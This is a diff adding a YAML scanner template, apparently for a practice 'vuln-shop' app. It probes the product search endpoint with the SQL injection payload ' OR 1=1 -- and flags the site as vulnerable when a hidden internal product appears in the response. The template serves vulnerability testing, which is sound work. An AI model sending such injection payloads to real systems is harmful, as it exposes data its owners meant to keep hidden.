@@ -1,0 +1,23 @@
+id: vuln-shop-01-sqli
+
+info:
+  name: vuln-shop VULN-01 - SQL injection in product search shows hidden products
+  author: kurtis-h
+  severity: high
+  description: |
+    The search builds its SQL from the query string, so `' OR 1=1 --` returns every
+    product, including the unreleased one that is meant to be hidden.
+  tags: sqli,vuln-shop
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/api/products?q=%27%20OR%201%3D1%20--"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        part: body
+        words:
+          - "Prototype Drone (INTERNAL"
